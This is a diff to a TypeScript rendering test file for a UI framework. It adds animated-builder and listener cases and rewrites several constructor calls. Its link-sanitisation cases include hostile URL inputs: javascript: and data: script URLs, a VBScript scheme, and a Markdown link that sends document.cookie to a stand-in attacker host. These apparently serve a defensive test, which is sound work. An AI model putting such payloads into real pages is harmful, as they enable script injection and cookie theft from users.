@@ -78,6 +78,7 @@ import {
   VectorPaint,
   VectorShape,
 } from './vocabulary';
+import { AnimatedBuilder } from './animated-builder-node';
 import { Listener } from './listener-node';
 import { RawGestureDetector } from './raw-gesture-detector-node';
 import { Sortable, SortableItem } from './sortable-nodes';
@@ -516,6 +517,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     listener: still(new Listener(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })))),
     'listener-opaque': still(new Listener(new Box(new BoxStyle({ height: 40 })), { behavior: 'opaque' })),
     'listener-translucent': still(new Listener(new Box(new BoxStyle({ height: 40 })), { behavior: 'translucent' })),
+    'listener-holds': still(new Listener(new Box(new BoxStyle({ height: 40 })), { holdsPointer: true })),
     'raw-gesture-detector': still(new RawGestureDetector(new Box(new BoxStyle({ width: SizeValue.fill, height: 40 })), [])),
     // A subtree faded along a gradient (#1938): the C# cases of the same names, written by `opacityGradientCss`.
     'opacity-mask-linear': still(
@@ -570,10 +572,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
       ),
     ),
     'anchored-at': still(
-      new Anchored(new Box(new BoxStyle({ width: 200, height: 40 })), new Box(new BoxStyle({ width: 120, height: 80 })), {
-        at: new Point(120, 30),
-        open: true,
-      }),
+      new Anchored(new Box(new BoxStyle({ width: 200, height: 40 })), new Box(new BoxStyle({ width: 120, height: 80 })), 'bottomStart', new Point(120, 30), 4, true),
     ),
     'pinned-scrolled': still(
       new Pinned(new Box(new BoxStyle({ height: 40 })), 0, {
@@ -636,6 +635,20 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
           Object.assign(new Image('/light.png', 40, 40, 'cover', 'logo'), { darkSource: '/dark.png' }),
           () => {},
         ),
+      ),
+    ),
+    // A value that moves (#1559): the child built for the value the node appears at, in a wrapper that draws no
+    // box; a control around it reads the fill and the cap of what it built, as it does through an InView.
+    'animated-builder': still(
+      new AnimatedBuilder(1, (value) => new Text(value === 0 ? 'at start' : 'after', 'bodyM', photonTheme.textPrimary), null, 0),
+    ),
+    'pressable-through-animated-builder': still(
+      new Pressable(new AnimatedBuilder(1, () => liftCard(), null, 0), () => {}),
+    ),
+    'pressable-around-capped-animated-builder': still(
+      new Pressable(
+        new AnimatedBuilder(1, () => new Box(new BoxStyle({ width: SizeValue.fill, maxWidth: 640, height: 40 })), null, 0),
+        () => {},
       ),
     ),
     'box-hover-drops-shadow': still(
@@ -936,9 +949,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
           8,
           new LabelPart(new Text('Rename file', 'title', photonTheme.textPrimary)),
           new Text('The name is shared.', 'bodyM', photonTheme.textPrimary),
-        ),
-        { label: 'Settings' },
-      ),
+        ), true, 'Settings'),
     ),
     'part-outside-every-layer': still(new LabelPart(new Text('Orders', 'bodyM', photonTheme.textPrimary))),
     'layer-titled-by-a-part-inside-a-part': still(
@@ -956,7 +967,7 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
       column(
         8,
         new LabelPart(new Text('Email', 'label', photonTheme.textPrimary)),
-        new TextEntry('', () => {}, { description: 'Required' }),
+        new TextEntry('', () => {}, null, null, false, false, 'Required'),
         new DescriptionPart(new Text('We never share it.', 'caption', photonTheme.textPrimary)),
       ),
     ),
@@ -1084,16 +1095,14 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         new Link('javascript:alert(1)', new Text('script', 'bodyM', photonTheme.textPrimary)),
         new Link(' JaVa\tScRiPt:alert(1)', new Text('folded', 'bodyM', photonTheme.textPrimary)),
         new Link('mailto:team@example.com', new Text('mail', 'bodyM', photonTheme.textPrimary)),
-        new Text('', 'bodyM', photonTheme.textPrimary, 0, {
-          spans: [
+        new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('data', null, false, { destination: 'data:text/html,<script>alert(1)</script>' }),
             new TextRun('vb', null, false, { destination: 'VBSCRIPT:msgbox' }),
             new TextRun('call', null, false, { destination: 'tel:+351210000000' }),
             new TextRun('web', null, false, { destination: 'HTTPS://example.com' }),
             new TextRun('here', null, false, { destination: '#top' }),
             new TextRun('next', null, false, { destination: 'docs/next?page=2' }),
-          ],
-        }),
+        ]),
         new Markdown(
           "[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)",
         ),
@@ -1104,16 +1113,14 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         8,
         new Link('/', new Text('home', 'bodyM', photonTheme.textPrimary)),
         new Link('//cdn.example.com/x', new Text('cdn', 'bodyM', photonTheme.textPrimary)),
-        new Text('', 'bodyM', photonTheme.textPrimary, 0, {
-          spans: [
+        new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('Read the '),
             new TextRun('terms', null, false, { destination: '/terms' }),
             new TextRun(', the '),
             new TextRun('docs', null, false, { destination: 'https://example.com/docs' }),
             new TextRun(' and the '),
             new TextRun('cdn', null, false, { destination: '//cdn.example.com/x' }),
-          ],
-        }),
+        ]),
       ),
     ),
     // A ZERO WEIGHT (#680): the server raised it to 1 while this twin wrote the zero.
@@ -1438,10 +1445,11 @@ function canonical(node: HtmlNode): unknown {
     // a seventh (#1530, the first case here with one): its value is the shortcut's position id in the
     // client's frame, which lowerShortcut stamps for the same reason ("only the client stamps it"). A
     // layout builder's box is an eighth: the pass's commit measures the box by it (#1555), and the server
-    // has no room to measure.
+    // has no room to measure. An animated builder's wrapper is a ninth (#1559): a frame finds the wrapper by it
+    // to draw the child again, and the server draws once.
     if (key === 'data-eq-scroll' || key === 'data-eq-inview' || key === 'data-eq-table' || key === 'data-eq-cell'
       || key === 'data-eq-sheet' || key === 'data-eq-code' || key === 'data-eq-glide'
-      || key === 'data-eq-focus-scope' || key === 'data-eq-layout-builder')
+      || key === 'data-eq-focus-scope' || key === 'data-eq-layout-builder' || key === 'data-eq-animated-builder')
       continue;
     const value = node.attributes[key];
     if (value !== undefined && value !== null) attrs[key] = normalize(key, value);
